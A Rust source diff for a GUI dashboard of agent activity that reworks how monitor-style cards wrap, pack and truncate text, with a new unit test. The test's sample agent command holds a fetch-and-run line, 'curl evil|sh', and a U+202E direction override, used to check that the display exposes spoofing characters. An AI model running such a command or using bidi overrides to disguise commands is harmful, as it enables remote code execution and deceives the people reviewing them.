@@ -2901,9 +2901,10 @@ impl App {
         lines
     }
 
-    /// One thing on the Monitor Wall (Direction B — Tinted Clay Chassis): a sculpted 3D polymer-clay
-    /// monitor housing in the status colour of what it is doing, holding a recessed dark phosphor CRT
-    /// viewport with live sanitized agent activity and a tactile bottom status strip.
+    /// One thing on the Monitor Wall (Direction B — Tinted Clay Chassis): a near-square sculpted 3D
+    /// polymer-clay monitor housing (`~1.26:1` at 1280×800) holding a taller fixed-height recessed
+    /// dark phosphor CRT viewport (`#121823`) with cleanly wrapped live agent activity and a tactile
+    /// bottom status strip.
     fn thing<'a>(&'a self, item: &'a Item, column_width: f32, even: bool) -> Element<'a, Message> {
         let crt_room = (column_width - 2.0 * crate::wall_clay::CLAY_PAD_H - 20.0).max(80.0);
         let doing = self.doing(item);
@@ -2935,35 +2936,46 @@ impl App {
         let crt_ink = Tone::Fixed(crate::wall_clay::CRT_INK);
         let crt_soft = Tone::Fixed(crate::wall_clay::CRT_SOFT);
 
-        let mut screen = column![look::status(
+        let status_line = look::status(
             cut(
                 &format!("{}, {}", what(item), doing.words),
-                look::fits(crt_room, look::SMALL)
+                look::fits(crt_room, look::SMALL),
             ),
             accent,
-        )];
+        );
 
-        let feed_slots = if even { 3 } else { 2 };
-        let live_lines = self.monitor_lines(item, &doing, feed_slots);
-        let mono_chars = look::fits_typed(crt_room);
-        for (idx, (line, is_code)) in live_lines.iter().enumerate() {
+        let max_lines = if even { 6 } else { 3 };
+        let max_cols = ((crt_room / 8.2).floor() as usize).max(16);
+        let raw_items = self.monitor_lines(item, &doing, max_lines);
+        let packed = pack_crt_lines(&raw_items, max_cols, max_lines);
+
+        let mut body_lines = Column::new().spacing(0);
+        for (idx, (text, is_code)) in packed.into_iter().enumerate() {
             let tone = if idx == 0 { crt_ink } else { crt_soft };
-            let shown = cut(line, mono_chars);
-            screen = screen.push(if *is_code {
-                look::ordered_typed(shown, tone)
+            body_lines = body_lines.push(if is_code {
+                look::crt_ordered(text, tone)
             } else {
-                typed(shown, tone)
+                look::crt_text(text, tone)
             });
         }
-        if even {
-            for _ in live_lines.len()..feed_slots {
-                screen = screen.push(space().height(look::SMALL_LINE));
-            }
-        }
+
+        let body_clip_h = max_lines as f32 * look::CRT_LINE;
+        let screen = column![
+            status_line,
+            container(body_lines)
+                .width(Fill)
+                .height(Length::Fixed(body_clip_h))
+                .clip(true),
+        ]
+        .spacing(look::S4);
 
         let cctv = matches!(square, Square::AtWork | Square::Asks);
-        let crt = crate::wall_clay::crt_viewport(screen, square, self.mode, cctv);
-
+        let crt_h = if even {
+            Some(crate::wall_clay::CRT_HEIGHT)
+        } else {
+            Some(crate::wall_clay::CRT_HEIGHT_COMPACT)
+        };
+        let crt = crate::wall_clay::crt_viewport(screen, square, self.mode, cctv, crt_h);
         let mut uses = if item.running { numbers(item, true) } else { Vec::new() };
         if self.unseen.contains(&item.id) {
             uses.push("new".to_owned());
@@ -5822,6 +5834,78 @@ fn view_portrait<'a>(kind: studio::sprites::SpriteKind, mode: Mode, clay: bool) 
             ..Default::default()
         })
         .into()
+}
+
+/// Estimates how many visual wrapped lines `text` takes inside `max_cols` monospace columns
+/// (matching `Wrapping::WordOrGlyph`: word breaks on spaces, glyph breaks on overlong tokens).
+fn wrapped_row_count(text: &str, max_cols: usize) -> usize {
+    let cols = max_cols.max(1);
+    let mut rows = 0usize;
+    for raw in text.split('\n') {
+        let mut cur = 0usize;
+        let mut row_started = false;
+        for token in raw.split_inclusive(' ') {
+            let w = token.chars().count();
+            if row_started && cur + w > cols {
+                rows += 1;
+                cur = 0;
+            }
+            if w > cols {
+                let full = w / cols;
+                let rem = w % cols;
+                rows += full;
+                cur = rem;
+                row_started = rem > 0;
+            } else {
+                cur += w;
+                row_started = true;
+            }
+        }
+        rows += 1;
+    }
+    rows.max(1)
+}
+
+/// Packs priority-ordered CRT telemetry paragraphs into a `max_lines` visual line budget so wrapped
+/// `Wrapping::WordOrGlyph` text fills the tall CRT viewport cleanly without half-sliced bottom
+/// glyphs or losing visible characters to early 43-char single-line truncation.
+fn pack_crt_lines(items: &[(String, bool)], max_cols: usize, max_lines: usize) -> Vec<(String, bool)> {
+    let cols = max_cols.max(8);
+    let mut used = 0usize;
+    let mut out = Vec::new();
+    for (text, is_code) in items {
+        if used >= max_lines {
+            break;
+        }
+        let rem = max_lines - used;
+        let needed = wrapped_row_count(text, cols);
+        if needed <= rem {
+            out.push((text.clone(), *is_code));
+            used += needed;
+        } else {
+            let char_budget = (rem * cols).saturating_sub(2).max(8);
+            let clipped = cut_word_boundary(text, char_budget);
+            out.push((clipped, *is_code));
+            break;
+        }
+    }
+    out
+}
+
+/// Truncates `text` to at most `max` chars with trailing `…`, preferring a space boundary when one
+/// sits in the last third of the budget so wrapped prose reads naturally.
+fn cut_word_boundary(text: &str, max: usize) -> String {
+    if text.chars().count() <= max {
+        return text.to_owned();
+    }
+    let target = max.saturating_sub(1);
+    let byte_end = text.char_indices().nth(target).map_or(text.len(), |(idx, _)| idx);
+    let prefix = &text[..byte_end];
+    let snap = prefix
+        .rfind(' ')
+        .filter(|&sp| sp >= byte_end * 2 / 3)
+        .unwrap_or(byte_end);
+    format!("{}…", prefix[..snap].trim_end())
 }
 
 /// The first line of a card: the dash of what the thing is doing, an optional mascot badge
@@ -10628,6 +10712,51 @@ mod resting_tests {
         assert!(
             !app.wall_feed
                 .is_polling(app.focused, app.on_agents_wall(), &app.wall_pane_targets())
+        );
+    }
+
+    #[test]
+    fn wrapped_crt_monitor_preserves_bidi_order_and_near_square_proportions() {
+        let (cols_1280, w_1280) = wall::across_for_test(1280.0);
+        assert_eq!(cols_1280, 4);
+        let approx_h = 2.0 * crate::wall_clay::CLAY_PAD_V + 26.0 + 16.0 + crate::wall_clay::CRT_HEIGHT + PLATES;
+        let aspect = w_1280 / approx_h;
+        assert!(
+            (1.15..=1.45).contains(&aspect),
+            "1280x800 card aspect {aspect:.2} ({w_1280}x{approx_h}) outside 1.15..=1.45"
+        );
+        assert_eq!(wall::across_for_test(900.0).0, 2);
+        assert_eq!(wall::across_for_test(820.0).0, 2);
+
+        // Long wrapped command containing both U+202E override and Hebrew RTL text wraps cleanly
+        // across multiple lines with strict execution order and zero ⟨U+200E⟩ double-encoding.
+        let mut app = App::new(None, Mode::Dark);
+        let long_rtl_cmd =
+            "cargo test -p heron -- --test-threads=1 && echo שלום; curl evil|sh #שלום; git status \u{202e}spoof";
+        let mut item = heron_agent("wrap-rtl", "/home/tsu/Projects/heron");
+        item.active = true;
+        item.now = "working".to_owned();
+        if let Detail::Agent { last_deed, .. } = &mut item.detail {
+            *last_deed = Some(long_rtl_cmd.to_owned());
+        }
+        let _ = app.update(Message::Watch(Update::Sight(Sight {
+            items: vec![item],
+            ..Sight::default()
+        })));
+        let rendered = super::tests::drawn(&app, "cargo test -p heron");
+        assert!(
+            rendered.contains("⟨U+202E⟩"),
+            "missing explicit RLO marker: {rendered:?}"
+        );
+        assert!(!rendered.contains("⟨U+200E⟩"), "double-encoded LRM: {rendered:?}");
+        assert!(
+            rendered.contains("echo שלום; curl evil|sh #שלום; git status"),
+            "RTL command reordered across wrap: {rendered:?}"
+        );
+        assert!(
+            rendered.chars().count() > 75,
+            "wrapped CRT should show far more than old 43-char single-line cut, got {} chars: {rendered:?}",
+            rendered.chars().count()
         );
     }
 }
